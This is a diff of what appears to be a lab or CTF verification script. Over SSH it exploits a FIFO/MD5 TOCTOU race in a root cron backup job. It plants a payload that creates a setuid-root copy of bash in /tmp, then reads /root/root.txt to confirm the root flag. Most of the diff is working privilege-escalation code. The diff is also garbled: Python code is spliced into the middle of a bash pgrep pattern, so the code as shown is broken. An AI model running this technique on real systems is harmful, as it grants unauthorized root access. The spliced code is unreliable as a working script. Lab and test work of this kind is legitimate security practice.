@@ -51,10 +51,65 @@ rm -f "$target" "$fifo" "$payload"
 mkfifo "$target"
 found=0
 for attempt in $(seq 1 90); do
-    if pgrep -f '^/usr/bin/md5sum /usr/local/share/race-scripts/offsite-backup.sh$' >/dev/null; then
-        found=1
-        break
-    fi
+    for pid in $(pgrep -f '^/usr/bin/md5sum /usr/local/share/race-scripts/offsite-backup.sh
+if [ "$found" -ne 1 ]; then
+    echo "root cron did not block on the FIFO within 90 seconds" >&2
+    exit 1
+fi
+mv "$target" "$fifo"
+cat > "$target" <<'PAYLOAD'
+#!/bin/bash
+cp /bin/bash /tmp/race-root-check
+chmod 4755 /tmp/race-root-check
+PAYLOAD
+chmod 0755 "$target"
+cat /usr/local/share/race-scripts/backup/offsite-backup.sh > "$fifo"
+ready=0
+for attempt in $(seq 1 20); do
+    if [ -u "$payload" ]; then ready=1; break; fi
+    sleep 1
+done
+if [ "$ready" -ne 1 ]; then
+    echo "replacement script did not execute with root privileges" >&2
+    exit 1
+fi
+"$payload" -p -c 'test "$(id -u)" = 0; printf "ROOT_UID="; id -u; cat /root/root.txt'
+"""
+        stdin, stdout, stderr = client.exec_command("timeout 130s bash -s", timeout=140)
+        stdin.write(remote_script)
+        stdin.flush()
+        stdin.channel.shutdown_write()
+        root_output = stdout.read().decode("utf-8", errors="replace")
+        root_error = stderr.read().decode("utf-8", errors="replace")
+        status = stdout.channel.recv_exit_status()
+        if status != 0:
+            raise AssertionError(
+                "max SSH session failed to win the FIFO/MD5 TOCTOU race: "
+                + (root_error or root_output[-2000:])
+            )
+        lines = [line.strip() for line in root_output.splitlines() if line.strip()]
+        if "ROOT_UID=0" not in lines or EXPECTED_ROOT not in lines:
+            raise AssertionError(
+                "privileged SSH session did not return UID 0 and the exact Root Flag: "
+                + repr(lines[-10:])
+            )
+        print("PASS: max SSH session won the real FIFO/MD5 TOCTOU race and retrieved the exact Root Flag")
+    finally:
+        client.close()
+
+
+if __name__ == "__main__":
+    main()
+ || true); do
+        for fd in /proc/$pid/fd/*; do
+            fd_type=$(stat -Lc '%F' "$fd" 2>/dev/null || true)
+            if [ "$fd_type" = fifo ]; then
+                found=1
+                break 2
+            fi
+        done
+    done
+    if [ "$found" -eq 1 ]; then break; fi
     sleep 1
 done
 if [ "$found" -ne 1 ]; then
